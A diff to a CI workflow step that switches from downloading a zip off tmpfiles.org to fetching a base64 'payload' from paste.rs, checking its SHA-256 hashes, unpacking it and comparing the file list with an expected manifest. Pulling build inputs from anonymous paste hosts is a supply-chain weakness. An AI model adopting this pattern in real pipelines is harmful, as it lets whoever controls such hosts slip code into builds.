@@ -23,12 +23,12 @@ jobs:
       - name: Download and verify the source payload
         run: |
           set -euo pipefail
-          LINK=$(curl -fsSL "https://tmpfiles.org/wLAAqY9lkp1T/sync_qcguardian_s3.zip" | grep -oE 'https://tmpfiles[.]org/dl/[^"]+sync_qcguardian_s3[.]zip' | head -1)
-          test -n "$LINK"
-          curl -fsSL -o /tmp/sync_qcguardian_s3.zip "$LINK"
-          echo "3da7ac8d68826284404eb444fceb611279380fa1c029538b5f60e68fa15fb037  /tmp/sync_qcguardian_s3.zip" | sha256sum -c -
+          curl -fsSL --max-time 60 https://paste.rs/ioGKD -o /tmp/payload.b64
+          echo "be38c9c31904bf1367331a31bbc84f458cae755fd9f6c8ed9f366cc285a80b87  /tmp/payload.b64" | sha256sum -c -
+          base64 -d /tmp/payload.b64 > /tmp/payload.tar.xz
+          echo "817eafc4798055f72f8e9d1141dcbbde2295516f1d1758d90206fb9ad2d235da  /tmp/payload.tar.xz" | sha256sum -c -
           rm -rf /tmp/sync_unpack && mkdir -p /tmp/sync_unpack
-          unzip -q /tmp/sync_qcguardian_s3.zip -d /tmp/sync_unpack
+          tar -xJf /tmp/payload.tar.xz -C /tmp/sync_unpack
           (cd /tmp/sync_unpack && find . -type f | sed 's|^[.]/||' | LC_ALL=C sort) > /tmp/actual_files.txt
           cat > /tmp/expected_files.txt <<'EOF_EXPECTED'
           devtools/qcguardianv81/s3/QcGuardS3.luau
